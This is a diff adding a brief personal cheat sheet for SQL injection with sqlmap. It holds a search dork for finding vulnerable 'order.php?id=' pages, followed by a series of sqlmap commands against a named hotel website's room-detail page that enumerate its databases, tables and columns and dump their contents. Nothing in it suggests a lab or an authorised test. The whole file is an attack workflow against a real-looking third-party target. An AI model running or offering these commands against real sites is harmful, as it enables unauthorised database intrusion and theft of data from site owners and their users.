@@ -1,0 +1,9 @@
+sql injection - sqlmap
+
+inurl:order.php?id=1
+
+sudo sqlmap -u http://www.embryohotel.com/room-detail.php?id=1 --dbs
+sudo sqlmap -u http://www.embryohotel.com/room-detail.php?id=1 -D information_schema --tables
+sudo sqlmap -u http://www.embryohotel.com/room-detail.php?id=1 -D information_schema -T TABLES --columns
+sudo sqlmap -u http://www.embryohotel.com/room-detail.php?id=1 -D information_schema -T TABLES -C TABLE_NAME --dump
+sudo sqlmap -u http://www.embryohotel.com/room-detail.php?id=1 -D information_schema -T TABLES -C USER_PRIVILEGES --dump
